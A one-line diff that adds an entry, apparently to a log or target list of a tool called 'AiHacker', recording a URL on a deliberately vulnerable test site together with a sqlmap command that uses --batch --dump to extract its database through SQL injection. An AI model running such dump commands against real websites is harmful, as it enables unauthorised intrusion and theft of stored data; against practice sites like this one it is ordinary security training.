@@ -1,0 +1,1 @@
+http://testphp.vulnweb.com/artists.php?artist=1 (GET)  # /usr/bin/sqlmap -u http://testphp.vulnweb.com/artists.php?artist=1 --batch --dump "--output-dir=/mnt/c/Users/HP/Desktop/AiHacker/Tools A/sqlmap"
